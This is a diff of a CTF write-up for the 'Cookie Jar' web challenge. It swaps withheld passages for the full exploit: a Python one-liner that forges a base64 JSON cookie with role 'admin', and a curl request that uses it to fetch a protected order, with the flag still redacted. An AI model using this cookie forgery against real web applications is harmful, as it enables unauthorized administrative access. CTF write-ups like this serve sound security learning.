@@ -5,11 +5,10 @@ title: "Cookie Jar — Netanix CTF Writeup"
 
 # Cookie Jar — Netanix CTF Writeup
 
-**Category:** Web | **Difficulty:** Easy
-**Points:** 300
+**Category:** Web Exploitation | **Target:** `https://i79bad96ddc11.chall.netanixctf.xyz`
 **Environment:** Garuda Linux · Fish Shell · Python 3 · cURL
 
-> **Public edition:** The final flag value and any single command that prints it directly are intentionally withheld. The investigation, explanations, and supporting commands are retained.
+**Flag:** `NxCTF{REDACTED}`
 
 ## 1. Challenge Overview
 
@@ -51,7 +50,20 @@ curl -isk "$TARGET/admin" \
 
 The cookie value was Base64-encoded JSON. A replacement cookie was constructed with an administrative role:
 
-The cookie is Base64-encoded JSON. Decode the existing value, inspect the fields that control identity and authorization, and determine whether the application verifies the cookie's integrity. Then construct a test value with a changed role and observe whether the server trusts the client-supplied data. The exact forged-cookie generator is left as an exercise.
+```fish
+set COOKIE (python3 -c '
+import base64
+import json
+
+data = {
+    "uid": 1,
+    "name": "Bishal",
+    "role": "admin"
+}
+
+print(base64.b64encode(json.dumps(data).encode()).decode())
+')
+```
 
 The forged cookie represented:
 
@@ -74,12 +86,19 @@ The server returned HTTP 200, indicating that administrative access had been obt
 
 ## 5. Retrieving the Protected Recipe
 
-The protected order endpoint was accessed using the forged cookie. The final request and response are omitted here because that response contains the flag directly. The important observation is that the server returned the protected Order #1337 — SECRET RECIPE after accepting the modified cookie.
+The protected order endpoint was accessed using the forged cookie:
+
+```fish
+curl -isk "$TARGET/orders/1337" \
+  -H "Cookie: jar=$COOKIE"
+```
+
+The response exposed the protected order identified as Order #1337 — SECRET RECIPE, including the challenge flag.
 
 **Cookie Jar — Final Flag**
 
 ```
-[flag withheld]
+NxCTF{REDACTED}
 ```
 
 ## 6. Security Analysis
